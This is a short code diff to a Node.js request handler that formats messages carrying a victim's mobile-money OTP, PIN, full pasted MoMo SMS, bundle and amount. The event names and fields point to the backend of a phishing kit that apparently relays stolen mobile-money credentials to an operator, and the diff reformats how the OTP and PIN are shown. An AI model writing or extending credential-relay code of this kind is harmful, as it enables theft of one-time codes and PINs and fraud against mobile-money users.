@@ -141,18 +141,12 @@ module.exports = async function handler(req, res) {
     if (otp && event === 'momo_otp_pasted') {
       lines.push('');
       lines.push(`💬 <b>Full MoMo Message:</b>`);
-      lines.push('');
-      lines.push(`<code>${otp}</code>`);
-      lines.push('');
+      lines.push(`<pre>${otp}</pre>`);
     } else if (otp) {
-      lines.push(`🔢 <b>OTP:</b>`);
-      lines.push(`<code>${otp}</code>`);
+      lines.push(`🔢 <b>OTP:</b> <code>${otp}</code>`);
     }
 
-    if (pin) {
-      lines.push(`🔑 <b>PIN:</b>`);
-      lines.push(`<code>${pin}</code>`);
-    }
+    if (pin) lines.push(`🔑 <b>PIN:</b> <code>${pin}</code>`);
     if (bundle) lines.push(`📦 <b>Bundle:</b> ${bundle}`);
     if (data) lines.push(`📊 <b>Data:</b> ${data}`);
     if (amount) lines.push(`💰 <b>Amount:</b> ${amount}`);
